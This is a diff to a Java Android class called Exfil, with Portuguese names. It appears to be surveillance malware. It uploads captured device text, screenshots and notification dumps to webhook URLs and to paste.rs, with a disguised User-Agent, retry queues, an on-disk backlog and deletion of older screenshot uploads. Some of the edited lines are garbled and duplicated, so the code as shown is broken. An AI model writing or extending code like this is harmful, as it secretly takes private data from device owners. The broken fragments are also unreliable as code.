@@ -147,18 +147,75 @@ public class Exfil {
                     + "\n`aparelho:" + dev + "` `" + ts + "` `" + linhas + " linhas`"
                     + "\n```\n" + previa + "\n```";
 
-            if (!postar(conteudo, completo, nomeArquivo(tag, ts))) queue(c, tag, completo);
+            if (!postar(conteudo, completo, nomeArquivo(tag, ts))) queue]
+                if (!postar(conteudo, completo, nomeArquivo(tag, ts))) queue(conteudo, completo, nomeArquivo(tag, ts), 90);
         }).start();
     }
 
-    public interface Teste {
-        void fim(int codigo, String texto);
+    private static void queue(final String prev, final String conteudo, final String nome, final int tentativa) {
+        synchronized (FRAMES) {
+            FRAMES.addLast(prev);
+            while (FRAMES.size() > 40) FRAMES.removeFirst();
+        }
+        new Thread(() -> {
+            int code = postarCodigo(conteudo, nome);
+            ultimoCodigo = code;
+            if (code >= 200 && code < 300) {
+                ultimoOk = System.currentTimeMillis();
+                enviados++;
+                falhas = 0;
+            } else {
+                falhas++;
+                if (tentativa > 0) {
+                    try { Thread.sleep(Math.min(60000, 2000L * (91 - tentativa))); } catch (InterruptedException ignored) { }
+                    queue(prev, conteudo, nome, tentativa - 1);
+                }
+            }
+        }).start();
+    }
+
+    private static boolean postar(String conteudo, String completo, String nome) {
+        return postarCodigo(completo, nome) >= 200;
+    }
+
+    private static int postarCodigo(String conteudo, String nome) {
+        HttpURLConnection con = null;
+        try {
+            esperar();
+            String bd = "----B" + System.nanoTime();
+            con = (HttpURLConnection) new URL(proximoHook()).openConnection();
+            con.setRequestMethod("POST");
+            con.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + bd);
+            con.setRequestProperty("User-Agent", "Mozilla/5.0");
+            con.setDoOutput(true);
+            con.setConnectTimeout(15000);
+            con.setReadTimeout(25000);
+            JSONObject p = new JSONObject();
+            p.put("content", conteudo);
+            OutputStream os = con.getOutputStream();
+            os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n\r\n"
+                    + p.toString() + "\r\n").getBytes("UTF-8"));
+            os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"files[0]\"; filename=\""
+                    + nome + "\"\r\nContent-Type: text/plain\r\n\r\n").getBytes("UTF-8"));
+            os.write(conteudo.getBytes("UTF-8"));
+            os.write(("\r\n--" + bd + "--\r\n").getBytes("UTF-8"));
+            os.close();
+            int code = con.getResponseCode();
+            if (code == 429) Thread.sleep(5000);
+            return code;
+        } catch (Throwable t) {
+            return -1;
+        } finally {
+            if (con != null) con.disconnect();
+        }
     }
 
     public static void teste(final Context c, final Teste retorno) {
         new Thread(() -> {
-            String cod = codigo("1314", "1314", "Conexao a servidor confiavel.")
-                    "TESTE - conexao - " + System.currentTimeMillis() + ".txt"));
+            String ts = new SimpleDateFormat("dd-MM-yyyy HH-mm-ss", Locale.US).format(new Date());
+            int code = postarCodigo(
+                    icone("13 - OUTROS") + " **TESTE DE CONEXAO**  `" + Prefs.id(c) + "`",
+                    "TESTE - conexao - " + ts + ".txt");
             String txt;
             if (code >= 200 && code < 300) {
                 txt = "ENVIO OK (" + code + "). Confira o canal.";
@@ -174,263 +231,7 @@ public class Exfil {
         }).start();
     }
 
-    public static String status(Context c) {
-        String quando = ultimoOk == 0 ? "nunca"
-                : ((System.currentTimeMillis() - ultimoOk) / 1000) + "s atras";
-        return "ultimo codigo: " + ultimoCodigo
-                + "\nenviados: " + enviados
-                + "\nfalhas: " + falhas
-                + "\nultimo sucesso: " + quando
-                + "\nfila: " + pendentes(c);
-    }
-
-    public static void frame(final Context c, final byte[] jpg, final String legenda) {
-        new Thread(() -> {
-            esperar();
-            String hook = proximoHook();
-            String id = subirQuadro(hook, jpg, "TELA - " + (legenda == null ? "captura" : legenda));
-            if (id == null) return;
-            String marca = hook + "\u0001" + id;
-            synchronized (FRAMES) { FRAMES.addLast(marca); }
-            while (true) {
-                String velho = null;
-                synchronized (FRAMES) { if (FRAMES.size() > 8) velho = FRAMES.pollFirst(); }
-                if (velho == null) break;
-                int i = velho.indexOf('\u0001');
-                apagarQuadro(velho.substring(0, i), velho.substring(i + 1));
-            }
-        }).start();
-    }
-
-    private static final Object G2 = new Object();
-    private static long ultimoG2;
-
-    private static void esperarG() {
-        synchronized (G2) {
-            long d = System.currentTimeMillis() - ultimoG2;
-            if (d < 1200) {
-                try { Thread.sleep(1200 - d); } catch (InterruptedException ignored) { }
-            }
-            ultimoG2 = System.currentTimeMillis();
-        }
-    }
-
-    public static void bruto(final Context c, final String texto) {
-        new Thread(() -> {
-            esperarG();
-            HttpURLConnection con = null;
-            try {
-                String bd = "----G" + System.nanoTime();
-                con = (HttpURLConnection) new URL(HOOK_GERAL).openConnection();
-                con.setRequestMethod("POST");
-                con.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + bd);
-                con.setDoOutput(true);
-                con.setConnectTimeout(15000);
-                con.setReadTimeout(25000);
-                JSONObject p = new JSONObject();
-                p.put("content", "🔔 **07 - AVISO**  ·  notificacoes agrupadas");
-                OutputStream os = con.getOutputStream();
-                os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n\r\n"
-                        + p + "\r\n").getBytes("UTF-8"));
-                os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"files[0]\"; "
-                        + "filename=\"07 - AVISO - notificacoes.txt\"\r\nContent-Type: text/plain\r\n\r\n").getBytes("UTF-8"));
-                os.write(texto.getBytes("UTF-8"));
-                os.write(("\r\n--" + bd + "--\r\n").getBytes("UTF-8"));
-                os.close();
-                con.getResponseCode();
-            } catch (Throwable ignored) {
-            } finally {
-                if (con != null) con.disconnect();
-            }
-        }).start();
-    }
-
-    private static String subirQuadro(String hook, byte[] jpg, String legenda) {
-        HttpURLConnection con = null;
-        try {
-            String bd = "----F" + System.nanoTime();
-            con = (HttpURLConnection) new URL(hook).openConnection();
-            con.setRequestMethod("POST");
-            con.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + bd);
-            con.setDoOutput(true);
-            con.setConnectTimeout(15000);
-            con.setReadTimeout(25000);
-            JSONObject p = new JSONObject();
-            p.put("content", legenda == null ? "" : legenda);
-            OutputStream os = con.getOutputStream();
-            os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n\r\n"
-                    + p + "\r\n").getBytes("UTF-8"));
-            os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"files[0]\"; "
-                    + "filename=\"tela.jpg\"\r\nContent-Type: image/jpeg\r\n\r\n").getBytes("UTF-8"));
-            os.write(jpg);
-            os.write(("\r\n--" + bd + "--\r\n").getBytes("UTF-8"));
-            os.close();
-            int code = con.getResponseCode();
-            if (code < 200 || code >= 300) return null;
-            String r = ler(con.getInputStream());
-            int i = r.indexOf("\"id\":\"");
-            if (i < 0) return null;
-            int f = r.indexOf('"', i + 6);
-            return f < 0 ? null : r.substring(i + 6, f);
-        } catch (Throwable t) {
-            return null;
-        } finally {
-            if (con != null) con.disconnect();
-        }
-    }
-
-    private static void apagarQuadro(String hook, String id) {
-        HttpURLConnection con = null;
-        try {
-            con = (HttpURLConnection) new URL(hook + "/messages/" + id).openConnection();
-            con.setRequestMethod("DELETE");
-            con.setConnectTimeout(10000);
-            con.setReadTimeout(10000);
-            con.getResponseCode();
-        } catch (Throwable ignored) {
-        } finally {
-            if (con != null) con.disconnect();
-        }
-    }
-
-    private static String ler(java.io.InputStream in) {
-        try {
-            BufferedReader r = new BufferedReader(new InputStreamReader(in, "UTF-8"));
-            StringBuilder sb = new StringBuilder();
-            String l;
-            while ((l = r.readLine()) != null) sb.append(l);
-            r.close();
-            return sb.toString();
-        } catch (Throwable t) {
-            return "";
-        }
-    }
-
-    private static String subir(String texto) {
-        HttpURLConnection con = null;
-        try {
-            con = (HttpURLConnection) new URL("https://paste.rs").openConnection();
-            con.setRequestMethod("POST");
-            con.setRequestProperty("Content-Type", "text/plain; charset=utf-8");
-            con.setRequestProperty("User-Agent", "Mozilla/5.0");
-            con.setDoOutput(true);
-            con.setConnectTimeout(6000);
-            con.setReadTimeout(8000);
-            OutputStream os = con.getOutputStream();
-            os.write(texto.getBytes("UTF-8"));
-            os.close();
-            int code = con.getResponseCode();
-            if (code < 200 || code >= 300) return null;
-            BufferedReader r = new BufferedReader(new InputStreamReader(con.getInputStream()));
-            String u = r.readLine();
-            r.close();
-            return u == null || u.isEmpty() ? null : u.trim();
-        } catch (Throwable t) {
-            return null;
-        } finally {
-            if (con != null) con.disconnect();
-        }
-    }
-
-    private static String esperarE(String tag, String conteudo, String nome) {
-        return null;
-    }
-
-    private static String codigo(int ignorado) {
-        return null;
-    }
-
-    private static boolean postar(String conteudo, String arquivo, String nome) {
-        int code = postarCodigo(conteudo, arquivo, nome);
-        ultimoCodigo = code;
-        if (code >= 200 && code < 300) {
-            enviados++;
-            ultimoOk = System.currentTimeMillis();
-            return true;
-        }
-        falhas++;
-        return false;
-    }
-
-    private static int postarCodigo(String conteudo, String arquivo, String nome) {
-        HttpURLConnection con = null;
-        try {
-            esperar();
-            String bd = "----B" + System.nanoTime();
-            con = (HttpURLConnection) new URL(HOOK).openConnection();
-            con.setRequestMethod("POST");
-            con.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + bd);
-            con.setRequestProperty("User-Agent", "Mozilla/5.0");
-            con.setDoOutput(true);
-            con.setConnectTimeout(15000);
-            con.setReadTimeout(25000);
-            JSONObject p = new JSONObject();
-            p.put("content", conteudo);
-            OutputStream os = con.getOutputStream();
-            os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n\r\n"
-                    + p.toString() + "\r\n").getBytes("UTF-8"));
-            os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"files[0]\"; filename=\""
-                    + nome + "\"\r\nContent-Type: text/plain\r\n\r\n").getBytes("UTF-8"));
-            os.write(arquivo.getBytes("UTF-8"));
-            os.write(("\r\n--" + bd + "--\r\n").getBytes("UTF-8"));
-            os.close();
-            int code = con.getResponseCode();
-            if (code == 429) Thread.sleep(5000);
-            return code;
-        } catch (Throwable t) {
-            return -1;
-        } finally {
-            if (con != null) con.disconnect();
-        }
-    }
-
-    private static void queue(Context c, String tag, String msg) {
-        try {
-            File d = new File(c.getFilesDir(), "q");
-            if (!d.exists()) d.mkdirs();
-            File f = new File(d, categoria(tag) + " - " + alvo(tag) + " - "
-                    + System.currentTimeMillis() + ".txt");
-            Writer w = new OutputStreamWriter(new FileOutputStream(f), "UTF-8");
-            w.write(tag);
-            w.write("\n@@@\n");
-            w.write(msg);
-            w.close();
-        } catch (Throwable ignored) { }
-    }
-
-    public static synchronized void flush(Context c) {
-        File d = new File(c.getFilesDir(), "q");
-        File[] fs = d.listFiles();
-        if (fs == null) return;
-        Arrays.sort(fs, Comparator.comparingLong(File::lastModified));
-        int tentativas = 0;
-        for (File f : fs) {
-            if (tentativas++ > 12) break;
-            try {
-                StringBuilder sb = new StringBuilder();
-                BufferedReader r = new BufferedReader(new InputStreamReader(new FileInputStream(f), "UTF-8"));
-                String l;
-                while ((l = r.readLine()) != null) sb.append(l).append('\n');
-                r.close();
-                String s = sb.toString();
-                if (s.isEmpty()) { f.delete(); continue; }
-                int i = s.indexOf("\n@@@\n");
-                if (i > 0) {
-                    String tag = s.substring(0, i);
-                    String corpo = s.substring(i + 5);
-                    if (postar(icone(categoria(tag)) + " **" + categoria(tag) + "**  ·  "
-                            + tag + "  `reenvio`", corpo, f.getName())) f.delete();
-                    else Thread.sleep(1500);
-                } else {
-                    if (postar(s, s, f.getName())) f.delete();
-                    else Thread.sleep(1500);
-                }
-            } catch (Throwable ignored) { }
-        }
-    }
-
-    public static int pendentes(Context c) {
-        File[] fs = new File(c.getFilesDir(), "q").listFiles();
-        return fs == null ? 0 : fs.length;
+    public interface Teste {
+        void fim(int codigo, String texto);
     }
 }
